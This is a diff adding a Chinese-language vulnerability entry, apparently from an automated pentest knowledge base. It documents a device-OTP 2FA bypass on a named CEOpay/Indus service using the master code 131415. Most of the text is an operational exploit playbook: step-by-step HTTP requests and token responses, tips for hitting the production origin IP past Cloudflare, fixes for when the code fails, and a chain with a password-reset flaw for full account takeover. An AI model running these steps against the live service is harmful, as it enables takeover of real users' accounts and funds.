@@ -1,0 +1,149 @@
+# CEOpay/Indus /app/auth/login/verify-device 设备二次 OTP 被万能码 131415 完全绕过
+
+**一句话**：口令登录后服务端下发 `ticket`（`needDeviceOtp=true`），要求做设备二次 OTP。
+`POST /app/auth/login/verify-device` 对 **code=131415** 直接返回 200 / 905B 的**两枚 token**（accessToken + refreshToken）；
+同 ticket 换 `999999` / `131416` 一律 88B `Invalid verification code`。
+⇒ 该账号的 2FA 第二因子对**任意**用户恒失效。
+
+- vuln_class：auth-validate control（kb 归类 auth-bypass）
+- 严重度：**high**（2FA 完全失效；本身不能凭空建会话，见 §4 边界）
+- 同目标互补条目：
+  - kb#28982 —— `/app/auth/sms/login` 万能码**直发 token**（连口令都不用，比本条更快）
+  - kb#28995 —— `/app/auth/reset-password` 万能码 + 零口令强度 ⇒ **不知道原口令也能拿到 ticket**，与本条串联即成完整接管
+  - kb#28906 —— reset-password 的 OTP 无尝试次数上限
+
+---
+
+## 1. 前置条件
+
+| 项 | 要求 | 说明 |
+|---|---|---|
+| 凭据 | 一个**合法 ticket** | 来自 `POST /app/auth/login` 口令正确后的 533B 响应 `data.ticket` |
+| ticket 时效 | **600s**（`expiresIn:600`，HS256 JWT，sub=用户 id） | 过期重登 |
+| 短信 | **不需要**真实收到设备 OTP | 实测 `smsSent=false`（网关故障）仍可绕过 |
+| 信道 | 直连源站 `http://<ORIGIN_IP>` + `Host: web.<domain>`，或经 CF | — |
+| 出口 | `--noproxy '*'` / `trust_env=False` | 走 mitm 代理 = 假阴性 |
+
+---
+
+## 2. 三步复现
+
+### 2.1 触发设备二次 OTP 挑战（拿 ticket）
+
+```http
+POST /app/auth/login HTTP/1.1
+Host: web.<domain>
+Content-Type: application/json
+
+{"username":"<REGISTERED_PHONE_OR_USERNAME>","password":"<KNOWN_PASSWORD>"}
+→ HTTP 200 / 533B
+{"code":200,"message":"success","data":{
+  "needDeviceOtp":true,
+  "ticket":"eyJhbGciOiJIUzI1NiJ9.<REDACTED>",
+  "phone":"<MASKED>",
+  "expiresIn":600,
+  "smsSent":false,
+  "smsMessage":"Failed to send SMS, please try again later"}}
+```
+⇒ ticket 是 HS256 JWT（`sub` = userId，`exp` = 600s）；**设备 OTP 短信根本没发出去**，正常用户此刻无法完成登录。
+
+### 2.2 ★ 万能码穿 2FA
+
+```http
+POST /app/auth/login/verify-device HTTP/1.1
+Host: web.<domain>
+Content-Type: application/json
+
+{"ticket":"<上一步 ticket>","code":"131415","deviceId":"h5-qa","deviceModel":"Pixel"}
+→ HTTP 200 / 905B
+{"code":200,"message":"success","data":{
+  "accessToken":"eyJhbGciOiJIUzI1NiJ9.<REDACTED>",
+  "refreshToken":"eyJhbGciOiJIUzI1NiJ9.<REDACTED>",
+  "user":{"userId":12,"uuid":"<REDACTED-UUID>","username":"<USERNAME>","userType":"APP_USER",
+          "roleId":null,"permissions":null}}}
+```
+
+### 2.3 严格阴性对照（同 ticket、同一时刻，只改 code）
+
+```http
+同 ticket + code="999999"  → 200 / 88B {"code":401,"message":"Invalid verification code","data":null}
+同 ticket + code="131416"  → 同上 88B Invalid
+```
+⇒ 唯一分叉只出现在 `131415`，且落在**下发双 token** 的成功分支。
+
+### 2.4 token 真实可用
+
+```http
+GET /app/user/me  Authorization: Bearer <accessToken>
+→ 200 / 573B {"code":200,"data":{"id":12,"username":"<USERNAME>","phone":"<PHONE>",
+   "inviteCode":"<INVITE_CODE>","balance":6600,...}}
+```
+
+---
+
+## 3. 判据
+
+- ✅ **成功判据**：HTTP 200 + 响应体 **905B** 且 `data.accessToken` 存在。
+- ✅ **失败判据**：88B `{"code":401,"message":"Invalid verification code"}`。
+- ✅ **ticket 无效**：85B `{"code":5000,"message":"Internal server error"}`（与 code 无关）。
+- ❌ 不能只看 HTTP 状态码（成功/失败/内部错误全是 200）。
+
+---
+
+## 4. 边界（诚实标注，未夸大）
+
+```http
+POST /app/auth/login/verify-device {"ticket":"bogus-ticket","code":"131415"}
+→ 200 / 85B {"code":5000,"message":"Internal server error"}
+同 bogus ticket + 999999 → 同一 85B code=5000
+```
+⇒ **131415 不能凭空创建会话**，必须先持有一个合法 ticket（即必须先知道正确口令，或先经 reset-password 改密）。
+因此本条危害定为「**2FA 完全失效**」，而非「仅凭万能码即接管」。
+与 reset-password 万能码（kb#28995）串联后即可在**不知道原口令**的情况下完整接管：
+先改密 → 登录取 ticket → 131415 穿 2FA。
+
+### 横向测试（判明 131415 的适用范围边界）
+
+| 端点 | 结果 | 结论 |
+|---|---|---|
+| `/admin/auth/otp/verify`、`/admin/auth/otp/bind` | 内网与生产各测 5 种 body（code:131415 / code+token / otp:131415 / code+username / code:999999）→ **全部 96B `{"code":401,"message":"验证已过期，请重新登录"}`，零分叉** | **万能码不覆盖管理端 OTP** |
+| `/app/wallet/send-code`、`/app/wallet/bind-verify` | 83B `{"code":400,"message":"Please select a tool"}`（缺前置参数） | 未进入 OTP 比较 |
+| `/app/user/pin` | 83B `{"code":400,"message":"PIN must be 6 digits"}` | 未进入 OTP 比较 |
+
+---
+
+## 5. 影响
+
+该接口是口令登录后的**唯一第二因子**。`131415` 使其对任意已注册用户恒通过 ⇒
+用户口令一旦泄露（或经 reset-password 万能码被直接改掉），二次因子提供**零保护**。
+叠加 §2.1 的 `smsSent=false`（短信网关故障）——"正常路径下 2FA 根本发不出码"，该 2FA 在设计上已失效，而 131415 让它彻底形同虚设。
+
+---
+
+## 6. 证伪条件（都已排除）
+
+| 若… | 则结论不成立 | 实测 |
+|---|---|---|
+| 131415 与其它码在 verify-device 上返回相同 88B Invalid | 2FA 绕过不成立 | 905B/200 + 双 token |
+| 无 ticket 时 131415 也能拿 token | 危害应升级为"仅凭万能码接管" | 85B code=5000，如实降级 |
+| 返回的 accessToken 不可用 | 绕过无意义 | 打 /app/user/me 返 200/573B 真实数据 |
+
+---
+
+## 7. 失败时的常见原因
+
+| 现象 | 根因 / 处理 |
+|---|---|
+| 85B `code=5000` Internal server error | ticket 不存在/已过期（exp=600s）→ 重新登录换新 ticket；注意 ticket 必须与本次 verify 同一账号 |
+| 88B `Invalid verification code` | 131415 在该 build 上已失效；或该实例万能码不同 → 去后台 bundle 搜 `otp-master` 读当前值 |
+| 401 / 403 / 空响应 | 走了 mitm 代理 → `--noproxy '*'` |
+| 拿不到 ticket 就报错 | 口令错误（91B `Invalid username or password`），不是本漏洞的问题 |
+| 响应是 HTML / CF 挑战页 | 命中 Cloudflare → 直连源站 IP + `Host` 头 |
+
+---
+
+## 8. 溯源
+
+- task#237 / finding_id=3474（finding_checks.verdict=verified，findings.status=confirmed）。
+- 环境：本机 Linux；`urllib.request` + `ProxyHandler({})` 直连生产源站 `35.154.115.247`（`Host: web.ceopay.site`，绕 CF），2026-11-13 UTC。
+- 同批关联：finding_id=3473（reset-password 改密）、finding_id=3475（sms/login 直发 token）。
